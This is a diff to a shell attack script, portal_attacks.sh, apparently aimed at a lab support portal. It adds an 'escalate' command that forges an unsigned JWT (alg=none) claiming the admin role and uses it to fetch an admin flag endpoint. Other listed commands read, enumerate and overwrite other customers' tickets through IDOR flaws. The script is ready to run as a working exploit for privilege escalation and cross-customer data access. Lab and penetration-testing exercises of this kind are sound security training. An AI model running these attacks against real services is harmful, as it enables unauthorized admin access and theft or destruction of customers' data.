@@ -5,6 +5,7 @@
 #   Attack 4  Cross-customer data leak (IDOR read)     ./portal_attacks.sh read <ticket_id>
 #   Attack 5  Enumeration (id oracle)                  ./portal_attacks.sh enum [max_id]
 #   Attack 6  Overwrite / destruction (IDOR write)     ./portal_attacks.sh edit <ticket_id> "<new body>"
+#   Attack 8  OAuth / token misuse (JWT alg=none)      ./portal_attacks.sh escalate
 #
 # You authenticate as an ORDINARY customer (e.g. alice) - the bugs let that
 # account reach other customers' tickets. Credentials come from the lab login
@@ -65,6 +66,24 @@ case "${1:-}" in
          -H 'Content-Type: application/json' -H "X-CSRF-Token: $tok" \
          --data "{\"body\":$(jstr "$body")}" | python3 -m json.tool
     ;;
+  escalate)                               # ---- Attack 8: JWT alg=none ----
+    login; tok="$(csrf)"
+    mine=$(curl -fsS -b "$JAR" -X POST "$TARGET/support/api/token" \
+                -H 'Content-Type: application/json' -H "X-CSRF-Token: $tok" \
+           | python3 -c 'import json,sys; print(json.load(sys.stdin)["token"])')
+    echo "# server issued us a customer token (role=customer):"; echo "  $mine"
+    # Forge an UNSIGNED token (alg=none) that claims the admin role.
+    forged=$(python3 - <<'PY'
+import base64, json
+b = lambda d: base64.urlsafe_b64encode(json.dumps(d, separators=(",", ":")).encode()).rstrip(b"=").decode()
+print(b({"alg": "none", "typ": "JWT"}) + "." + b({"sub": 0, "role": "admin"}) + ".")
+PY
+)
+    echo "# forged admin token (no signature):"; echo "  $forged"
+    echo "# GET /support/api/admin/flag with the forged token:"
+    curl -fsS -b "$JAR" "$TARGET/support/api/admin/flag" \
+         -H "Authorization: Bearer $forged" | python3 -m json.tool
+    ;;
   *)
-    echo "usage: $0 {read <id> | enum [max] | edit <id> <body>}" >&2; exit 2 ;;
+    echo "usage: $0 {read <id> | enum [max] | edit <id> <body> | escalate}" >&2; exit 2 ;;
 esac
